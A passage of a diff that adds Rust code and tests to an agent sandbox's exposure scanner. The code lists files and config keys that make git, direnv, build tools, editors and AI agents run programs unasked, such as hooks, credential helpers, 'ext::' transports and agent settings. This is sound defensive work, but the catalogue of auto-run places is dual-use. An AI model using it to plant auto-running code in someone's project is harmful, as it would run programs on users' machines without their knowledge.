++        let Some(record) = record::read_json::<FilesRecord>(&path, MAX_FILE)? else {
++            return Ok(None);
++        };
++        record::check_version(record.version, VERSION)?;
++        Ok(Some(record.at(root)))
++    };
++    match read() {
++        Ok(record) => record,
++        Err(error) => {
++            record::set_aside(&path, &error);
++            None
++        }
++    }
++}
+diff --git a/crates/agent_sandbox/src/exposure/git_files.rs b/crates/agent_sandbox/src/exposure/git_files.rs
+new file mode 100644
+index 0000000..5a530e6
+--- /dev/null
++++ b/crates/agent_sandbox/src/exposure/git_files.rs
+@@ -0,0 +1,222 @@
++//! Zeo (0632): the files that decide which programs git runs in a repository: its hooks, its
++//! config, and what the config leads to. Found by reading them as git does, never with git.
++
++use std::fs::DirEntry;
++use std::io;
++use std::path::{Path, PathBuf};
++
++use super::snapshot::{SKIPPED, is_direnv, is_gone, text_of};
++use crate::git_config_file::{config_entries, config_path};
++use crate::root_git::{line_path, read_file};
++
++pub(super) const GIT: &str = ".git";
++/// How the record names a hook of the folder `core.hooksPath` leads to, and a file the config
++/// includes: both may be anywhere.
++const HOOKS_PATH: &str = "core.hooksPath ";
++const INCLUDED: &str = "include ";
++
++/// The most hooks, or worktrees, read of one folder: git knows some thirty hooks.
++const MAX_ENTRIES: usize = 1_000;
++/// The largest config whose references are followed.
++const MAX_CONFIG: u64 = 1 << 20;
++/// The most files a config may lead to; git itself follows includes ten deep.
++const MAX_INCLUDED: usize = 100;
++
++pub(super) struct GitFile {
++    /// Starts with `.git`, wherever the file is.
++    pub name: String,
++    pub path: PathBuf,
++}
++
++/// Those of one repository.
++#[derive(Default)]
++pub(super) struct GitFiles {
++    /// Some may not exist.
++    pub files: Vec<GitFile>,
++    /// There may be more: a bound left them out, or only git finds them, or nobody can read where
++    /// they are.
++    pub is_cut: bool,
++}
++
++impl GitFiles {
++    fn add(&mut self, name: String, path: PathBuf) {
++        self.files.push(GitFile { name, path });
++    }
++
++    /// What is in `folder`; nothing when there is none.
++    fn entries(&mut self, folder: &Path) -> Vec<DirEntry> {
++        let entries = std::fs::read_dir(folder);
++        let entries = entries.and_then(|entries| entries.take(MAX_ENTRIES + 1).collect());
++        let mut entries: Vec<DirEntry> = entries.unwrap_or_else(|error: io::Error| {
++            self.is_cut |= !is_gone(&error);
++            Vec::new()
++        });
++        self.is_cut |= entries.len() > MAX_ENTRIES;
++        entries.truncate(MAX_ENTRIES);
++        entries
++    }
++
++    /// The hooks in `folder`, without the samples git puts there: it runs none of those.
++    fn hooks(&mut self, folder: &Path) -> Vec<(String, PathBuf)> {
++        let entries = self.entries(folder).into_iter();
++        entries
++            .filter(|entry| !entry.path().is_dir())
++            .map(|entry| (text_of(&entry.file_name()), entry.path()))
++            .filter(|(name, _)| !name.ends_with(".sample"))
++            .collect()
++    }
++}
++
++/// Whether the file the record calls `name` is a hook of a repository (`true`) or anything else
++/// of one; `None` when it is of no repository.
++pub(super) fn is_hook(name: &str) -> Option<bool> {
++    let rest = if name == GIT {
++        ""
++    } else if let Some(rest) = name.strip_prefix(".git/") {
++        rest
++    } else if name.ends_with("/.git") {
++        ""
++    } else {
++        name.split_once("/.git/")?.1
++    };
++    Some(rest.starts_with("hooks/") || rest.starts_with(HOOKS_PATH))
++}
++
++/// The files of the repository in `folder`. Blocking.
++pub(super) fn git_files(folder: &Path) -> GitFiles {
++    let dot_git = folder.join(GIT);
++    let mut git = GitFiles::default();
++    let meta = match std::fs::metadata(&dot_git) {
++        Ok(meta) => meta,
++        Err(error) => {
++            git.is_cut = !is_gone(&error);
++            return git;
++        }
++    };
++    let mut git_dir = dot_git.clone();
++    // The file a linked worktree and a submodule have, or a link: where it leads counts too.
++    if !dot_git.symlink_metadata().is_ok_and(|meta| meta.is_dir()) {
++        git.add(GIT.to_owned(), dot_git.clone());
++    }
++    if meta.is_file() {
++        let Some(target) = read_line_path(&dot_git, b"gitdir: ") else {
++            return git;
++        };
++        git_dir = folder.join(target);
++    }
++    let common = read_line_path(&git_dir.join("commondir"), b"")
++        .map_or_else(|| git_dir.clone(), |common| git_dir.join(common));
++    let configs = [
++        ("config", common.join("config")),
++        ("config.worktree", git_dir.join("config.worktree")),
++    ];
++    for (name, path) in &configs {
++        git.add(format!("{GIT}/{name}"), path.clone());
++    }
++    for (name, path) in git.hooks(&common.join("hooks")) {
++        git.add(format!("{GIT}/hooks/{name}"), path);
++    }
++    // Of the worktrees made from this one, wherever they are. What such a config leads to is of
++    // that folder: the setting itself is compared.
++    if git_dir == common {
++        for worktree in git.entries(&common.join("worktrees")) {
++            let name = text_of(&worktree.file_name());
++            let config = worktree.path().join("config.worktree");
++            git.add(format!("{GIT}/worktrees/{name}/config.worktree"), config);
++        }
++    }
++    let mut seen: Vec<PathBuf> = configs.into_iter().map(|(_, path)| path).collect();
++    let mut at = 0;
++    while let Some(config) = seen.get(at).cloned() {
++        at += 1;
++        let led_to = references(&config, folder);
++        git.is_cut |= led_to.is_cut;
++        for include in led_to.included {
++            if seen.contains(&include) {
++                continue;
++            }
++            if seen.len() == MAX_INCLUDED {
++                git.is_cut = true;
++                break;
++            }
++            let name = format!("{GIT}/{INCLUDED}{}", text_of(include.as_os_str()));
++            git.add(name, include.clone());
++            seen.push(include);
++        }
++        for hooks_folder in led_to.hooks {
++            // Among the project's files they are found as those are.
++            let place = hooks_folder.strip_prefix(folder);
++            if place.is_ok_and(|place| is_looked_into(folder, place)) {
++                continue;
++            }
++            for (_, path) in git.hooks(&hooks_folder) {
++                let name = format!("{GIT}/{HOOKS_PATH}{}", text_of(path.as_os_str()));
++                git.add(name, path);
++            }
++        }
++    }
++    git
++}
++
++/// Whether the look at the project comes to `place` in `folder`, one it looks through.
++fn is_looked_into(folder: &Path, place: &Path) -> bool {
++    let is_entered = place.components().all(|part| {
++        let name = part.as_os_str().to_string_lossy().to_ascii_lowercase();
++        name != GIT && name != ".." && !is_direnv(&name) && !SKIPPED.contains(&name.as_str())
++    });
++    is_entered && !is_linked(folder, place)
++}
++
++/// Whether `place` in `folder` is reached through a link: a look at the project follows none.
++fn is_linked(folder: &Path, place: &Path) -> bool {
++    let mut above = place.ancestors();
++    above.any(|above| !above.as_os_str().is_empty() && folder.join(above).is_symlink())
++}
++
++/// The path after `start` in the one-line file at `path`.
++fn read_line_path(path: &Path, start: &[u8]) -> Option<PathBuf> {
++    let text = read_file(path, MAX_CONFIG).ok()?;
++    let line = line_path(text.strip_prefix(start)?).ok()?;
++    Some(PathBuf::from(line))
++}
++
++#[derive(Default)]
++struct References {
++    included: Vec<PathBuf>,
++    hooks: Vec<PathBuf>,
++    /// It may lead to more: it cannot be read, or only git finds what it names (`~user/`).
++    is_cut: bool,
++}
++
++/// The files `config` includes, whatever their condition, and the folders its `core.hooksPath`
++/// names.
++fn references(config: &Path, work_tree: &Path) -> References {
++    let mut led_to = References::default();
++    let entries = match read_file(config, MAX_CONFIG).and_then(|text| config_entries(&text)) {
++        Ok(entries) => entries,
++        Err(error) => {
++            led_to.is_cut = !is_gone(&error);
++            return led_to;
++        }
++    };
++    let base = config.parent().unwrap_or(work_tree);
++    for entry in entries {
++        let Some(value) = entry.value.filter(|value| !value.is_empty()) else {
++            continue;
++        };
++        let led = if entry.section.starts_with("include") && entry.key == "path" {
++            config_path(&value, base).map(|path| led_to.included.push(path))
++        } else if entry.section == "core" && entry.key == "hookspath" {
++            let value = value.strip_prefix(b":(optional)").unwrap_or(&value);
++            config_path(value, work_tree).map(|path| led_to.hooks.push(path))
++        } else {
++            continue;
++        };
++        led_to.is_cut |= led.is_err();
++    }
++    led_to
++}
++
++#[cfg(test)]
++#[path = "git_files_tests.rs"]
++mod tests;
+diff --git a/crates/agent_sandbox/src/exposure/git_files_tests.rs b/crates/agent_sandbox/src/exposure/git_files_tests.rs
+new file mode 100644
+index 0000000..2eb9d2b
+--- /dev/null
++++ b/crates/agent_sandbox/src/exposure/git_files_tests.rs
+@@ -0,0 +1,192 @@
++//! 0632: the files that decide what git runs in a repository are found without running git.
++
++use super::*;
++use crate::exposure::snapshot::tests::{folder, write};
++
++fn git_files(folder: &Path) -> Vec<GitFile> {
++    super::git_files(folder).files
++}
++
++fn names(files: &[GitFile]) -> Vec<&str> {
++    let mut names: Vec<&str> = files.iter().map(|file| file.name.as_str()).collect();
++    names.sort_unstable();
++    names
++}
++
++fn path_of<'a>(files: &'a [GitFile], name: &str) -> &'a Path {
++    &files
++        .iter()
++        .find(|file| file.name == name)
++        .unwrap_or_else(|| panic!("no {name}"))
++        .path
++}
++
++#[test]
++fn git_files_of_a_repository() {
++    let temp = folder(&[
++        (".git/config", "[core]\n\tbare = false\n"),
++        (".git/HEAD", "ref: refs/heads/main\n"),
++        (".git/hooks/pre-commit.sample", ""),
++        (".git/hooks/pre-commit", ""),
++    ]);
++    assert_eq!(
++        names(&git_files(temp.path())),
++        [
++            ".git/config",
++            ".git/config.worktree",
++            ".git/hooks/pre-commit"
++        ]
++    );
++    assert!(git_files(&temp.path().join("nowhere")).is_empty());
++}
++
++/// A linked worktree has its config and hooks in the main one's `.git`, and a submodule in that of
++/// the repository it is in.
++#[test]
++fn git_files_of_a_linked_worktree() {
++    let temp = folder(&[
++        ("main/.git/config", ""),
++        ("main/.git/hooks/pre-push", ""),
++        ("main/.git/worktrees/w/commondir", "../..\n"),
++        ("main/.git/worktrees/w/config.worktree", ""),
++        ("w/.git", "gitdir: ../main/.git/worktrees/w\n"),
++    ]);
++    let files = git_files(&temp.path().join("w"));
++    assert_eq!(
++        names(&files),
++        [
++            ".git",
++            ".git/config",
++            ".git/config.worktree",
++            ".git/hooks/pre-push"
++        ]
++    );
++    let main = temp.path().canonicalize().unwrap().join("main/.git");
++    let real = |name| path_of(&files, name).canonicalize().unwrap();
++    assert_eq!(real(".git/config"), main.join("config"));
++    assert_eq!(
++        real(".git/config.worktree"),
++        main.join("worktrees/w/config.worktree")
++    );
++    assert_eq!(real(".git/hooks/pre-push"), main.join("hooks/pre-push"));
++
++    // Git in that worktree reads its own config wherever it was opened from.
++    assert_eq!(
++        names(&git_files(&temp.path().join("main"))),
++        [
++            ".git/config",
++            ".git/config.worktree",
++            ".git/hooks/pre-push",
++            ".git/worktrees/w/config.worktree"
++        ]
++    );
++
++    write(temp.path(), "w/.git", "not a repository");
++    assert_eq!(names(&git_files(&temp.path().join("w"))), [".git"]);
++}
++
++#[test]
++fn git_files_a_config_leads_to() {
++    let temp = folder(&[
++        ("extra", "[include]\n\tpath = more\n\tpath = extra\n"),
++        ("more", "[core]\n\thooksPath = ../hooks\n"),
++        ("hooks/commit-msg", ""),
++        ("app/.githooks/pre-push", ""),
++        ("app/node_modules/hooks/post-commit", ""),
++        (
++            "app/.git/config",
++            "[include]\n\tpath = ../../extra\n\
++             [includeIf \"onbranch:x\"]\n\tpath = missing\n\
++             [core]\n\thooksPath = .githooks\n\thooksPath = node_modules/hooks\n",
++        ),
++    ]);
++    let app = temp.path().join("app");
++    let files = git_files(&app);
++    let listed = names(&files);
++    let has = |start: &str, end: &str| {
++        listed
++            .iter()
++            .any(|name| name.starts_with(start) && name.ends_with(end))
++    };
++    assert!(has(".git/include ", "/extra"), "{listed:?}");
++    assert!(has(".git/include ", "/more"), "{listed:?}");
++    assert!(has(".git/include ", "/missing"), "{listed:?}");
++    assert!(
++        has(".git/core.hooksPath ", "hooks/commit-msg"),
++        "{listed:?}"
++    );
++    assert!(
++        has(".git/core.hooksPath ", "node_modules/hooks/post-commit"),
++        "nobody looks into node_modules: {listed:?}"
++    );
++    assert!(
++        !has("", "pre-push"),
++        "found among the project's own files: {listed:?}"
++    );
++}
++
++/// Among the project's files, a look follows no link and leaves direnv's cache.
++#[test]
++fn git_files_of_hooks_no_look_comes_to() {
++    let temp = folder(&[
++        ("shared/pre-push", ""),
++        ("app/.direnv/hooks/pre-commit", ""),
++        (
++            "app/.git/config",
++            "[core]\n\thooksPath = .githooks\n\thooksPath = .direnv/hooks\n",
++        ),
++    ]);
++    let app = temp.path().join("app");
++    std::os::unix::fs::symlink("../shared", app.join(".githooks")).expect("a link");
++    let files = git_files(&app);
++    let listed = names(&files);
++    for hook in [".githooks/pre-push", ".direnv/hooks/pre-commit"] {
++        let name = format!(".git/{HOOKS_PATH}{}", app.join(hook).display());
++        assert!(listed.contains(&name.as_str()), "{hook}: {listed:?}");
++    }
++}
++
++/// What is left out of them is said: too many, or what only git finds, or nobody can read.
++#[test]
++fn git_files_say_when_there_may_be_more() {
++    let is_cut = |config: &str| {
++        let temp = folder(&[(".git/config", config)]);
++        super::git_files(temp.path()).is_cut
++    };
++    let include = |at| format!("[include]\n\tpath = {at}\n");
++    assert!(!is_cut(&include("missing".to_owned())));
++    assert!(!is_cut("[core]\n\thooksPath = ~/hooks\n"));
++    assert!(is_cut(&include("~somebody/config".to_owned())));
++    assert!(is_cut("[core]\n\thooksPath = ~somebody/hooks\n"));
++    assert!(is_cut("nothing git reads"));
++    let includes: Vec<String> = (0..MAX_INCLUDED)
++        .map(|at| include(at.to_string()))
++        .collect();
++    assert!(is_cut(&includes.concat()));
++
++    let temp = folder(&[(".git/config", "")]);
++    for at in 0..MAX_ENTRIES {
++        write(temp.path(), &format!(".git/hooks/{at}"), "");
++    }
++    assert!(!super::git_files(temp.path()).is_cut);
++    write(temp.path(), ".git/hooks/pre-push", "");
++    assert!(super::git_files(temp.path()).is_cut);
++}
++
++#[test]
++fn git_files_are_told_by_name() {
++    for (name, hook) in [
++        (".git/hooks/pre-commit", Some(true)),
++        ("lib/.git/hooks/pre-commit", Some(true)),
++        (".git/core.hooksPath /x/.git/y", Some(true)),
++        (".git/include /x/.git/hooks/y", Some(false)),
++        (".git/worktrees/hooks/config.worktree", Some(false)),
++        (".git/config", Some(false)),
++        (".git", Some(false)),
++        ("lib/.git", Some(false)),
++        (".github/hooks/x", None),
++        ("package.json", None),
++    ] {
++        assert_eq!(is_hook(name), hook, "{name}");
++    }
++}
+diff --git a/crates/agent_sandbox/src/exposure/programs.rs b/crates/agent_sandbox/src/exposure/programs.rs
+new file mode 100644
+index 0000000..df9b127
+--- /dev/null
++++ b/crates/agent_sandbox/src/exposure/programs.rs
+@@ -0,0 +1,485 @@
++//! Zeo (0632): the files of a project that start a program, and what in each of them does.
++//!
++//! These are the files a tool reads and acts on without being told their name: git its hooks,
++//! direnv an `.envrc`, a language server a `build.rs`, Zeo a task list. And the scripts: what can be
++//! started by its name alone. A source file runs too, once the program it is part of does; no list
++//! can name those, and the alert says that this one does not.
++
++use std::collections::BTreeMap;
++
++use serde_json::Value;
++
++use super::git_files::is_hook;
++use crate::git_config_file::config_entries;
++use crate::hook_seal::{HOOK_MANAGER_ENTRIES, LEFTHOOK_IN_DOT_CONFIG};
++
++/// How a file comes to run something. The alert lists them in this order: first what runs without
++/// anyone asking for it by name.
++#[derive(Clone, Copy, Debug, PartialEq, Eq, PartialOrd, Ord, Hash)]
++pub(super) enum Kind {
++    GitHook,
++    GitConfig,
++    /// The hooks a manager keeps among the project's files: husky, pre-commit, lefthook.
++    HookManager,
++    Envrc,
++    ZedSettings,
++    McpServers,
++    ClaudeSettings,
++    /// What other agents read in a project: MCP servers, hooks and plugins to run.
++    AgentSettings,
++    /// Tasks and debug sessions, Zed's and VS Code's, which Zed reads too.
++    Tasks,
++    PackageJson,
++    CargoManifest,
++    BuildFile,
++    /// Known by its extension, or by the permission to run it.
++    Script,
++}
++
++/// Read by a build tool, a language server or a shell's environment on their own: cargo and
++/// rust-analyzer, make, just, npm, Yarn, pnpm and Bun, Bundler, Gradle, Zig, Swift, Mix, Nix, dev
++/// containers. Compose's have a rule of their own ([`is_found_by_compose`]).
++const BUILD_FILES: &[&str] = &[
++    "build.rs",
++    "rust-analyzer.toml",
++    "rust-toolchain",
++    "rust-toolchain.toml",
++    "makefile",
++    "gnumakefile",
++    "justfile",
++    ".justfile",
++    ".npmrc",
++    ".yarnrc",
++    ".yarnrc.yml",
++    ".pnpmfile.cjs",
++    ".pnpmfile.mjs",
++    "bunfig.toml",
++    "gemfile",
++    "build.gradle",
++    "build.gradle.kts",
++    "settings.gradle",
++    "settings.gradle.kts",
++    "build.zig",
++    "package.swift",
++    "mix.exs",
++    "flake.nix",
++    "shell.nix",
++    "default.nix",
++    "devcontainer.json",
++    ".devcontainer.json",
++];
++
++/// JavaScript tools whose configuration is a program, or names one to load, by its name without the
++/// extension. ESLint's server and Prettier read theirs once a file is opened or saved, Tailwind's
++/// and Svelte's servers too; the others are read by what a dev server or a build starts.
++const JS_CONFIGS: &[&str] = &[
++    ".eslintrc",
++    "eslint.config",
++    ".prettierrc",
++    "prettier.config",
++    "tailwind.config",
++    "svelte.config",
++    "postcss.config",
++    "vite.config",
++    "astro.config",
++    "next.config",
++    "nuxt.config",
++    "webpack.config",
++];
++
++/// The folders whose files are known by the folder's name. One that is a link is looked into all
++/// the same: the tools follow it.
++pub(super) const KNOWN_FOLDERS: &[&str] = &[
++    ".zed",
++    ".vscode",
++    ".claude",
++    ".codex",
++    ".gemini",
++    ".qwen",
++    ".cursor",
++    ".opencode",
++    ".cargo",
++    ".config",
++    ".direnv",
++    "mise",
++    ".mise",
++    ".husky",
++    ".lefthook",
++    ".lefthook-local",
++    ".devcontainer",
++];
++
++const SHELL_EXTENSIONS: &[&str] = &[
++    "sh", "bash", "zsh", "fish", "ksh", "csh", "tcsh", "nu", "command", "ps1", "bat", "cmd",
++];
++
++/// What the file at `path`, relative to a folder of the project, runs something as; `None` for
++/// any other file. Letter case does not matter: on some disks `.ENVRC` is `.envrc`.
++pub(super) fn known_as(path: &str) -> Option<Kind> {
++    let path = path.to_ascii_lowercase();
++    let mut parts = path.rsplit('/');
++    let name = parts.next()?;
++    let folder = parts.next().unwrap_or_default();
++    let above = parts.next().unwrap_or_default();
++    let kind = match (folder, name) {
++        (".zed", "settings.json") => Kind::ZedSettings,
++        (".zed", "tasks.json" | "debug.json") | (".vscode", "tasks.json" | "launch.json") => {
++            Kind::Tasks
++        }
++        (".claude", "settings.json" | "settings.local.json") => Kind::ClaudeSettings,
++        // As the loaders of Codex and the documentation of the others have it, on 2026-12-23.
++        (".codex", "config.toml" | "hooks.json")
++        | (".gemini" | ".qwen", "settings.json")
++        | (".cursor", "mcp.json" | "hooks.json")
++        | (_, "opencode.json" | "opencode.jsonc") => Kind::AgentSettings,
++        ("plugins" | "plugin", _) if above == ".opencode" => Kind::AgentSettings,
++        (".cargo", "config" | "config.toml") => Kind::BuildFile,
++        (_, ".mcp.json") => Kind::McpServers,
++        (_, ".envrc") => Kind::Envrc,
++        // What nix-direnv keeps of a Nix shell: its `use flake` in an `.envrc` runs that.
++        (".direnv", name) if name.ends_with(".rc") => Kind::Envrc,
++        (_, "package.json") => Kind::PackageJson,
++        (_, "cargo.toml") => Kind::CargoManifest,
++        (_, name)
++            if BUILD_FILES.contains(&name)
++                || is_found_by_compose(name)
++                || is_js_config(name)
++                || is_mise_config(above, folder, name) =>
++        {
++            Kind::BuildFile
++        }
++        (".config", name) if LEFTHOOK_IN_DOT_CONFIG.contains(&name) => Kind::HookManager,
++        _ if path
++            .split('/')
++            .any(|part| HOOK_MANAGER_ENTRIES.contains(&part)) =>
++        {
++            Kind::HookManager
++        }
++        (_, name) if is_shell_script(name) => Kind::Script,
++        _ => return None,
++    };
++    Some(kind)
++}
++
++/// What the file the record of a project calls `name` runs something as.
++pub(super) fn kind_of(name: &str) -> Kind {
++    match is_hook(name) {
++        Some(true) => Kind::GitHook,
++        Some(false) => Kind::GitConfig,
++        None => known_as(name).unwrap_or(Kind::Script),
++    }
++}
++
++fn is_js_config(name: &str) -> bool {
++    let stem = name.rsplit_once('.').map_or(name, |(stem, _)| stem);
++    JS_CONFIGS.contains(&name) || JS_CONFIGS.contains(&stem)
++}
++
++/// What `docker compose up` finds without being told, and the file it lays over that one. A
++/// container it starts can be given the whole disk.
++fn is_found_by_compose(name: &str) -> bool {
++    let stem = name.strip_suffix(".yaml").or(name.strip_suffix(".yml"));
++    let stem = stem.map(|stem| stem.strip_suffix(".override").unwrap_or(stem));
++    matches!(stem, Some("compose" | "docker-compose"))
++}
++
++/// mise's own, which a shell that has mise reads in every folder it enters: under the names of its
++/// documentation (mise.jdx.dev/configuration.html), one for an environment included.
++fn is_mise_config(above: &str, folder: &str, name: &str) -> bool {
++    let is_own = |folder: &str| matches!(folder, "mise" | ".mise");
++    name.ends_with(".toml")
++        && (name.starts_with("mise.")
++            || name.starts_with(".mise.")
++            || (is_own(folder) && name.starts_with("config."))
++            || (is_own(above) && folder == "conf.d"))
++}
++
++fn is_shell_script(name: &str) -> bool {
++    name.rsplit_once('.')
++        .is_some_and(|(_, extension)| SHELL_EXTENSIONS.contains(&extension))
++}
++
++/// What of a file starts a program, by the name its user knows it by: a script of a
++/// `package.json`, a server of an `.mcp.json`. The values are only compared.
++pub(super) type Parts = BTreeMap<String, String>;
++
++/// The parts of `text`, a file of `kind`. `None` when all of it counts: the kind has no parts, or
++/// this is not a text of that kind, and what its reader makes of it is anyone's guess.
++pub(super) fn parts(kind: Kind, text: &str) -> Option<Parts> {
++    match kind {
++        Kind::GitConfig => git_parts(text),
++        Kind::ZedSettings => Some(json_parts(&json(text)?, ZED_SETTINGS)),
++        Kind::McpServers => Some(json_parts(&json(text)?, MCP_SERVERS)),
++        Kind::ClaudeSettings => Some(json_parts(&json(text)?, CLAUDE_SETTINGS)),
++        Kind::PackageJson => Some(json_parts(&json(text)?, PACKAGE_JSON)),
++        Kind::CargoManifest => cargo_parts(text),
++        Kind::Tasks => Some(task_parts(json(text)?)),
++        Kind::GitHook
++        | Kind::HookManager
++        | Kind::Envrc
++        | Kind::AgentSettings
++        | Kind::BuildFile
++        | Kind::Script => None,
++    }
++}
++
++/// Settings and task files may hold comments and trailing commas; their readers take them. An
++/// empty file sets nothing.
++fn json(text: &str) -> Option<Value> {
++    if text.trim().is_empty() {
++        return Some(Value::Object(serde_json::Map::new()));
++    }
++    settings::parse_json_with_comments(text).ok()
++}
++
++/// A place in a JSON file. `*` stands for every key, and the part's name starts at the key number
++/// `named`: `scripts.postinstall` is `postinstall` to who reads it.
++struct Place {
++    path: &'static [&'static str],
++    named: usize,
++}
++
++const fn place(path: &'static [&'static str]) -> Place {
++    Place { path, named: 0 }
++}
++
++const fn child(path: &'static [&'static str]) -> Place {
++    Place { path, named: 1 }
++}
++
++const PACKAGE_JSON: &[Place] = &[
++    child(&["scripts", "*"]),
++    // Hook managers that keep their hooks here: husky 4, simple-git-hooks, yorkie, lint-staged.
++    place(&["husky"]),
++    place(&["simple-git-hooks"]),
++    place(&["gitHooks"]),
++    place(&["lint-staged"]),
++    // What is otherwise in a `.prettierrc` or an `.eslintrc`: the plugins to load, among it.
++    place(&["prettier"]),
++    place(&["eslintConfig"]),
++];
++
++const MCP_SERVERS: &[Place] = &[child(&["mcpServers", "*"])];
++
++/// The keys that name a command, and those that decide which one runs unasked.
++const CLAUDE_SETTINGS: &[Place] = &[
++    place(&["hooks", "*"]),
++    place(&["disableAllHooks"]),
++    place(&["statusLine"]),
++    place(&["subagentStatusLine"]),
++    place(&["fileSuggestion"]),
++    place(&["apiKeyHelper"]),
++    place(&["awsAuthRefresh"]),
++    place(&["awsCredentialExport"]),
++    place(&["gcpAuthRefresh"]),
++    place(&["otelHeadersHelper"]),
++    place(&["env"]),
++    place(&["permissions"]),
++    place(&["sandbox"]),
++    place(&["enableAllProjectMcpServers"]),
++    place(&["enabledMcpjsonServers"]),
++    place(&["enabledPlugins"]),
++    place(&["extraKnownMarketplaces"]),
++];
++
++/// What a project's settings can have Zeo start: a language server or debug adapter, with the
++/// options that name programs to them, a formatter, an MCP server, a terminal, a dev server.
++const ZED_SETTINGS: &[Place] = &[
++    place(&["lsp", "*"]),
++    place(&["dap", "*"]),
++    place(&["context_servers", "*"]),
++    place(&["terminal"]),
++    place(&["devtools"]),
++    place(&["load_direnv"]),
++    place(&["formatter"]),
++    // Older files name the formatter here, and are still read; "on" starts the one there is.
++    place(&["format_on_save"]),
++    place(&["code_actions_on_format"]),
++    place(&["prettier"]),
++    place(&["language_servers"]),
++    place(&["enable_language_server"]),
++    place(&["languages", "*", "formatter"]),
++    place(&["languages", "*", "format_on_save"]),
++    place(&["languages", "*", "code_actions_on_format"]),
++    place(&["languages", "*", "prettier"]),
++    place(&["languages", "*", "language_servers"]),
++    place(&["languages", "*", "enable_language_server"]),
++];
++
++fn json_parts(value: &Value, places: &[Place]) -> Parts {
++    let mut parts = Parts::new();
++    for place in places {
++        collect(value, place.path, place.named, &mut Vec::new(), &mut parts);
++    }
++    parts
++}
++
++fn collect(value: &Value, path: &[&str], named: usize, keys: &mut Vec<String>, parts: &mut Parts) {
++    let Some((key, rest)) = path.split_first() else {
++        let name = keys.get(named..).unwrap_or_default().join(".");
++        parts.insert(name, value.to_string());
++        return;
++    };
++    let Some(object) = value.as_object() else {
++        // Not what belongs here. Whoever reads it may still make something of it.
++        if !keys.is_empty() {
++            parts.insert(keys.join("."), value.to_string());
++        }
++        return;
++    };
++    for (name, value) in object {
++        if *key == "*" || key == name {
++            keys.push(name.clone());
++            collect(value, rest, named, keys, parts);
++            keys.pop();
++        }
++    }
++}
++
++/// The build script a manifest names, when it is not `build.rs`: rust-analyzer has cargo run it as
++/// soon as the project is opened.
++fn cargo_parts(text: &str) -> Option<Parts> {
++    let manifest = text.parse::<toml::Table>().ok()?;
++    let mut parts = Parts::new();
++    // The second is an older name of the first.
++    for section in ["package", "project"] {
++        let section = manifest.get(section);
++        if let Some(script) = section.and_then(|section| section.get("build")) {
++            parts.insert("build".to_owned(), format!("{script:?}"));
++        }
++    }
++    Some(parts)
++}
++
++/// The entries of a task or debug file by their label, and what else the file sets: VS Code's
++/// `inputs` run commands, and its older files have one command for all tasks.
++fn task_parts(value: Value) -> Parts {
++    let mut parts = Parts::new();
++    match value {
++        Value::Array(entries) => add_tasks(entries, &mut parts),
++        Value::Object(object) => {
++            for (key, value) in object {
++                match value {
++                    Value::Array(entries)
++                        if matches!(key.as_str(), "tasks" | "configurations" | "compounds") =>
++                    {
++                        add_tasks(entries, &mut parts)
++                    }
++                    _ if matches!(key.as_str(), "version" | "$schema") => {}
++                    value => add(&mut parts, key, &value),
++                }
++            }
++        }
++        value => add(&mut parts, String::new(), &value),
++    }
++    parts
++}
++
++fn add_tasks(entries: Vec<Value>, parts: &mut Parts) {
++    for entry in entries {
++        let label = ["label", "name", "taskName", "script", "command"]
++            .iter()
++            .find_map(|key| entry.get(key)?.as_str())
++            .unwrap_or_default()
++            .to_owned();
++        add(parts, label, &entry);
++    }
++}
++
++/// Two entries may have one name: both count.
++fn add(parts: &mut Parts, name: String, value: &Value) {
++    let there = parts.entry(name).or_default();
++    there.push_str(&value.to_string());
++    there.push('\n');
++}
++
++/// The settings git documents as naming a program, or a file or folder that can name one
++/// (git-config(1), git-lfs-config(5)). The subsection, `[filter "lfs"]`, is not looked at.
++const GIT_KEYS: &[(&str, &[&str])] = &[
++    ("browser", &["cmd", "path"]),
++    (
++        "core",
++        &[
++            "alternaterefscommand",
++            "askpass",
++            "editor",
++            "fsmonitor",
++            "gitproxy",
++            "hookspath",
++            "pager",
++            "sshcommand",
++        ],
++    ),
++    ("credential", &["helper"]),
++    (
++        "diff",
++        &["command", "external", "guitool", "textconv", "tool"],
++    ),
++    ("difftool", &["cmd", "path"]),
++    ("filter", &["clean", "process", "smudge"]),
++    ("gc", &["recentobjectshook"]),
++    ("gpg", &["defaultkeycommand", "program"]),
++    ("guitool", &["cmd"]),
++    ("help", &["browser"]),
++    ("hook", &["command", "enabled", "event"]),
++    ("imap", &["tunnel"]),
++    ("include", &["path"]),
++    ("includeif", &["path"]),
++    ("instaweb", &["browser", "httpd", "modulepath"]),
++    ("interactive", &["difffilter"]),
++    (
++        "lfs",
++        &["args", "clean", "path", "smudge", "standalonetransferagent"],
++    ),
++    ("man", &["cmd", "path", "viewer"]),
++    ("merge", &["driver", "guitool", "tool"]),
++    ("mergetool", &["cmd", "path"]),
++    ("protocol", &["allow"]),
++    ("remote", &["receivepack", "uploadpack", "vcs"]),
++    (
++        "sendemail",
++        &["cccmd", "headercmd", "sendmailcmd", "smtpserver", "tocmd"],
++    ),
++    ("sequence", &["editor"]),
++    ("tar", &["command"]),
++    ("trailer", &["cmd", "command"]),
++    ("uploadpack", &["packobjectshook"]),
++    ("web", &["browser"]),
++];
++
++fn runs_a_program(section: &str, key: &str, value: &str) -> bool {
++    match (section, key) {
++        // `!` starts a command of the shell's; without it they name a command of git's.
++        ("alias", _) | ("submodule", "update") => value.trim_start().starts_with('!'),
++        // One name for each command of git's, so the keys are any.
++        ("pager", _) => true,
++        // `ext::sh -c …`: a transport is a program of its own.
++        ("remote" | "submodule", "url" | "pushurl") => value.contains("::"),
++        _ => GIT_KEYS
++            .iter()
++            .any(|(name, keys)| *name == section && keys.contains(&key)),
++    }
++}
++
++/// `None` for a config git itself would refuse to read.
++fn git_parts(text: &str) -> Option<Parts> {
++    let mut parts = Parts::new();
++    for entry in config_entries(text.as_bytes()).ok()? {
++        let value = entry
++            .value
++            .map(|value| String::from_utf8_lossy(&value).into_owned());
++        if !runs_a_program(&entry.section, &entry.key, value.as_deref().unwrap_or("")) {
++            continue;
++        }
++        // Several values may stand under one name, and their order counts.
++        let there = parts
++            .entry(format!("{}.{}", entry.section, entry.key))
++            .or_default();
++        there.push_str(&format!("{value:?}\n"));
++    }
++    Some(parts)
++}
++
++#[cfg(test)]
++#[path = "programs_tests.rs"]
++mod tests;
+diff --git a/crates/agent_sandbox/src/exposure/programs_tests.rs b/crates/agent_sandbox/src/exposure/programs_tests.rs
+new file mode 100644
+index 0000000..67b88d5
+--- /dev/null
++++ b/crates/agent_sandbox/src/exposure/programs_tests.rs
